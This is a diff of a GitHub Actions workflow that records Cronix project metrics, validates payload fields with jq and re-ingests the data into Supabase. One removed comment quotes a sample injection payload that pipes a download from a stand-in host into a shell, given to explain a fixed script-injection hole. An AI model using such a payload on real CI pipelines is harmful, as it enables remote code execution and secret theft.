@@ -1,49 +1,33 @@
 # ============================================================
 # UPDATE CRONIX STATS
-# This workflow is triggered by a webhook FROM the Cronix repo.
-#
-# The sending half lives in the Cronix repo and is NOT set up yet: nothing there
-# has ever posted this dispatch, which is why cronix-stats.json has not moved
-# since the manual run on 2026-06-20. To wire it up, add to a Cronix workflow:
-#
-#   curl -X POST \
-#     -H "Authorization: token ${{ secrets.PORTFOLIO_PAT }}" \
-#     -H "Accept: application/vnd.github.v3+json" \
-#     https://api.github.com/repos/ROMEROLUIS15/portafolio-luis-romero/dispatches \
-#     -d '{"event_type":"cronix-stats-update","client_payload":{...}}'
-#
-# The repo name matters: this comment used to say `portafolio_lerh`, which is the
-# local folder name, not the repository — that URL 404s. See the README for the
-# full payload and the PORTFOLIO_PAT secret it needs.
+# The sender lives in the Cronix repo: it posts a `cronix-stats-update`
+# repository_dispatch with the values it measured (see CRONIX_SETUP.md).
+# tests_total is not part of that payload: it comes from Cronix CI evidence,
+# which also becomes profile-metrics.json so both files always agree.
 # ============================================================
 name: Update Cronix Stats
 
 on:
   repository_dispatch:
     types: [cronix-stats-update]
-  # Also allow manual trigger for testing
+  # Also allow manual trigger for testing. An empty input keeps the stored value.
   workflow_dispatch:
     inputs:
       appointments_total:
         description: 'Total appointments managed'
         required: false
-        default: '251'
-      appointments_this_month:
-        description: 'Appointments this month'
-        required: false
-        default: '38'
       active_tenants:
         description: 'Active tenants'
         required: false
-        default: '4'
-      tests_total:
-        description: 'Total tests written'
-        required: false
-        default: '1600'
       last_commit_msg:
         description: 'Last commit message from Cronix'
         required: false
         default: 'Manual update'
+
+# One run at a time: both JSON files and the vector store are rewritten.
+concurrency:
+  group: update-cronix-stats
+  cancel-in-progress: false
 
 jobs:
   update-stats:
@@ -56,6 +40,8 @@ jobs:
         uses: actions/checkout@v4
         with:
           token: ${{ secrets.GITHUB_TOKEN }}
+          # A queued run must start from the branch head, not from the event SHA.
+          ref: ${{ github.ref }}
 
       - name: Validate Supabase ingestion configuration
         env:
@@ -69,76 +55,108 @@ jobs:
             exit 1
           fi
 
-      - name: Build stats JSON
-        # Every payload-controlled value arrives through the environment. A
-        # `${{ }}` expansion is substituted into the script *before* bash runs
-        # it, so a commit message like `"; curl evil.sh | sh; #` used to execute
-        # as code. Reading them as env vars means bash only ever sees data.
+      - name: Set up Node
+        uses: actions/setup-node@249970729cb0ef3589644e2896645e5dc5ba9c38 # v6.5.0
+        with:
+          node-version: '24'
+          package-manager-cache: false
+
+      - name: Set up Deno
+        uses: denoland/setup-deno@22d081ff2d3a40755e97629de92e3bcbfa7cf2ed # v2.0.5
+        with:
+          deno-version: 'v2.9.8'
+          cache: false
+
+      # Runs before any tracked file changes: the smoke evidence requires a
+      # clean checkout. A failure here keeps the stored test figures.
+      - name: Prepare offline RAG evidence
+        run: |
+          set -euo pipefail
+          dir="$RUNNER_TEMP/cronix-evidence"
+          mkdir -p "$dir"
+          if ! { npm ci --ignore-scripts --no-audit --no-fund &&
+                 deno cache --config supabase/functions/deno.json supabase/functions/chat/local-smoke.test.ts; } >"$dir/setup.log" 2>&1 ||
+             ! npm run --silent metrics:smoke:local >"$dir/rag.json"; then
+            rm -f "$dir/rag.json"
+            echo "::warning::Offline smoke evidence failed. tests_total and profile-metrics.json keep their stored values."
+          fi
+
+      - name: Collect Cronix CI evidence
         env:
-          IN_APPOINTMENTS: ${{ github.event.client_payload.appointments_total || inputs.appointments_total }}
-          IN_MONTHLY:      ${{ github.event.client_payload.appointments_this_month || inputs.appointments_this_month }}
-          IN_TENANTS:      ${{ github.event.client_payload.active_tenants || inputs.active_tenants }}
-          IN_TESTS:        ${{ github.event.client_payload.tests_total || inputs.tests_total }}
-          IN_COMMIT_MSG:   ${{ github.event.client_payload.last_commit_msg || inputs.last_commit_msg }}
-          IN_COMMIT_TYPE:  ${{ github.event.client_payload.commit_type }}
-          IN_VERSION:      ${{ github.event.client_payload.version }}
+          CRONIX_ACTIONS_READ_TOKEN: ${{ secrets.CRONIX_ACTIONS_READ_TOKEN }}
+        run: |
+          set -euo pipefail
+          dir="$RUNNER_TEMP/cronix-evidence"
+          if [ -f "$dir/rag.json" ] &&
+             ! node scripts/profile-metrics-preview.mjs "$dir/rag.json" profile-metrics.json --candidate-output "$dir/candidate.json"; then
+            rm -f "$dir/candidate.json"
+            echo "::warning::Cronix CI evidence failed. tests_total and profile-metrics.json keep their stored values."
+          fi
+
+      - name: Build stats JSON
+        id: stats
+        # The payload is read from the environment as data. A `${{ }}` expansion
+        # inside `run` would be executed by bash. toJSON also preserves a
+        # measured 0, which the `||` expression operator would discard.
+        env:
+          PAYLOAD: ${{ toJSON(github.event.client_payload) }}
+          MANUAL:  ${{ toJSON(inputs) }}
         run: |
           set -euo pipefail
 
           [ -f cronix-stats.json ] || echo '{}' > cronix-stats.json
 
-          # Keep the stored figure when the payload omits a field or sends
-          # something that is not a plain integer. Hardcoded fallbacks used to
-          # live here and silently rewrote real numbers with stale ones; the
-          # file itself is the better default.
-          keep_number() {
-            local incoming="$1" path="$2" seed="$3" stored
-            stored=$(jq -r "$path // $seed" cronix-stats.json)
-            case "$incoming" in
-              ''|*[!0-9]*) printf '%s' "$stored" ;;
-              *)           printf '%s' "$incoming" ;;
-            esac
-          }
+          candidate="$RUNNER_TEMP/cronix-evidence/candidate.json"
+          tests=null
+          if [ -f "$candidate" ]; then
+            tests=$(jq -e '.metrics[] | select(.key == "cronix.tests_passed") | .value' "$candidate")
+            cp "$candidate" profile-metrics.json
+            echo "profile_metrics_updated=true" >> "$GITHUB_OUTPUT"
+          fi
 
-          APPOINTMENTS=$(keep_number "${IN_APPOINTMENTS:-}" '.appointments_total'       251)
-          MONTHLY=$(keep_number      "${IN_MONTHLY:-}"      '.appointments_this_month'  38)
-          TENANTS=$(keep_number      "${IN_TENANTS:-}"      '.active_tenants'           4)
-          TESTS=$(keep_number        "${IN_TESTS:-}"        '.tests_total'              1600)
-
-          # Only the first line of a commit message belongs in a changelog entry.
-          COMMIT_MSG=$(printf '%s' "${IN_COMMIT_MSG:-Update}" | head -1)
-
-          # jq emits every string field, so quotes, backslashes or newlines in
-          # the commit message cannot break the document — the old version built
-          # the JSON by concatenating strings and a single quote corrupted it.
+          # A missing or invalid field keeps the stored value; without a stored
+          # value the key is omitted. Measured values are never seeded here.
           jq -n \
-            --argjson appointments "$APPOINTMENTS" \
-            --argjson monthly      "$MONTHLY" \
-            --argjson tenants      "$TENANTS" \
-            --argjson tests        "$TESTS" \
-            --arg     version      "${IN_VERSION:-1.0.0}" \
-            --arg     commit_msg   "$COMMIT_MSG" \
-            --arg     commit_type  "${IN_COMMIT_TYPE:-feat}" \
-            --arg     now          "$(date -u +%Y-%m-%dT%H:%M:%SZ)" \
-            --arg     day          "$(date -u +%Y-%m-%d)" \
-            --argjson changelog    "$(jq '.changelog // []' cronix-stats.json)" \
-            '{
-              appointments_total:            $appointments,
-              appointments_this_month:       $monthly,
-              active_tenants:                $tenants,
-              uptime_pct:                    99.8,
-              tests_total:                   $tests,
-              rls_policies:                  59,
-              rls_tables:                    32,
-              edge_functions:                9,
-              anti_hallucination_layers:     6,
-              anti_hallucination_mechanisms: 13,
-              ci_checks:                     138,
-              version:                       $version,
-              last_updated:                  $now,
-              last_commit_msg:               $commit_msg,
-              changelog: ([{date: $day, type: $commit_type, msg: $commit_msg}] + $changelog)[0:9]
-            }' > cronix-stats.json.tmp
+            --slurpfile stored cronix-stats.json \
+            --argjson tests "$tests" \
+            --arg now "$(date -u +%Y-%m-%dT%H:%M:%SZ)" \
+            --arg day "$(date -u +%Y-%m-%d)" \
+            '
+            def object: if type == "object" then . else {} end;
+            def count:
+              if type == "string" and test("^[0-9]+$") then tonumber
+              elif type == "number" then .
+              else null end
+              | if . != null and . >= 0 and . == floor then . else null end;
+            def line: if type == "string" then (split("\n")[0] // "" | rtrimstr("\r")) else "" end;
+            def given($k): env[$k] | (fromjson? // null) | object;
+
+            (given("MANUAL") + given("PAYLOAD")) as $in
+            | $stored[0] as $s
+            | ($in.last_commit_msg | line) as $msg
+            | ($msg != "" and $msg != "Cronix update") as $news
+            | {
+                appointments_total:            (($in.appointments_total | count) // $s.appointments_total),
+                active_tenants:                (($in.active_tenants | count) // $s.active_tenants),
+                tests_total:                   ($tests // $s.tests_total),
+                rls_policies:                  (($in.rls_policies | count) // $s.rls_policies),
+                rls_tables:                    (($in.rls_tables | count) // $s.rls_tables),
+                edge_functions:                (($in.edge_functions | count) // $s.edge_functions),
+                anti_hallucination_layers:     6,
+                anti_hallucination_mechanisms: 13,
+                pgtap_asserts:                 (($in.pgtap_asserts | count) // $s.pgtap_asserts // $s.ci_checks),
+                version:                       (($in.version | line | select(test("^v?[0-9]+([.][0-9]+)+([-+][0-9A-Za-z.+-]+)?$"))) // $s.version),
+                last_updated:                  $now,
+                last_commit_msg:               (if $news then $msg else $s.last_commit_msg end),
+                changelog: (
+                  if $news then
+                    ([{date: $day, type: (($in.commit_type | line | select(. != "")) // "feat"), msg: $msg}]
+                      + ($s.changelog // []))[0:9]
+                  else $s.changelog // [] end
+                )
+              }
+            | with_entries(select(.value != null))
+            ' > cronix-stats.json.tmp
 
           mv cronix-stats.json.tmp cronix-stats.json
           jq empty cronix-stats.json   # fail loudly rather than commit broken JSON
@@ -147,14 +165,9 @@ jobs:
         run: |
           git config user.name  "github-actions[bot]"
           git config user.email "github-actions[bot]@users.noreply.github.com"
-          git add cronix-stats.json
-          git diff --staged --quiet || git commit -m "chore: update cronix-stats.json [skip ci]"
+          git add cronix-stats.json profile-metrics.json
+          git diff --staged --quiet || git commit -m "chore: update Cronix metrics [skip ci]"
           git push
-
-      - name: Set up Deno for knowledge sync
-        uses: denoland/setup-deno@v2
-        with:
-          deno-version: v2.x
 
       - name: Re-ingest cronix-stats.json and clear stale cache
         env:
@@ -164,3 +177,13 @@ jobs:
         run: |
           set -euo pipefail
           deno run --config supabase/functions/deno.json --no-lock --allow-read --allow-net --allow-env scripts/ingest.ts --source=cronix-stats.json
+
+      - name: Ingest profile metrics
+        if: steps.stats.outputs.profile_metrics_updated == 'true'
+        env:
+          SUPABASE_URL:              ${{ secrets.SUPABASE_URL }}
+          SUPABASE_ANON_KEY:         ${{ secrets.SUPABASE_ANON_KEY }}
+          SUPABASE_SERVICE_ROLE_KEY: ${{ secrets.SUPABASE_SERVICE_ROLE_KEY }}
+        run: |
+          set -euo pipefail
+          deno run --config supabase/functions/deno.json --no-lock --allow-read --allow-net --allow-env scripts/profile-metrics-ingest.ts
